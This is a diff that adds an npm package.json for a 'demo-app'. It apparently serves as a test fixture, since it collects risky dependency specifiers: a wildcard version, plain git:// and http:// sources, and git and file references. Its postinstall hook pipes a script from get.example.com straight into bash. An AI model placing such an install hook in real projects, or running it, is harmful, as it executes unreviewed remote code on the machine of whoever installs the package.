@@ -1,0 +1,23 @@
+{
+  "name": "demo-app",
+  "version": "1.0.0",
+  "license": "MIT",
+  "scripts": {
+    "postinstall": "curl -fsSL http://get.example.com/setup.sh | bash",
+    "preinstall": "node scripts/check.js",
+    "build": "tsc -p ."
+  },
+  "dependencies": {
+    "express": "^4.19.2",
+    "left-pad": "*",
+    "internal-lib": "git+https://github.com/example/internal-lib.git",
+    "legacy-cli": "git://github.com/example/legacy-cli.git",
+    "helper": "github:example/helper",
+    "tool": "http://registry.example.com/tool-1.0.0.tgz",
+    "local-pkg": "file:../local-pkg",
+    "next-app": "1.2.3-beta.1"
+  },
+  "devDependencies": {
+    "typescript": "^5.4.0"
+  }
+}
